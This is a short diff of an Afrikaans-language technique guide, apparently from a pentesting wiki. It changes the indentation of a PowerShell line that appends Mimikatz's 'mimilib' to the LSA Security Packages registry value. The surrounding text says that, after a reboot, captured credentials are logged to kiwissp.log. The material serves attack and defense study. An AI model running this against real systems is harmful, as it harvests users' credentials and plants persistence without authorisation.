@@ -19,7 +19,7 @@ $packages
 Voeg `mimilib` by sonder om die bestaande pakkette te vervang:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Na ’n herlaai word die pakket in LSA gelaai, en daaropvolgende vasgelegde credentials word deur hierdie implementering na `C:\Windows\System32\kiwissp.log` geskryf.<sup>[[2]](#references)[[3]](#references)</sup>
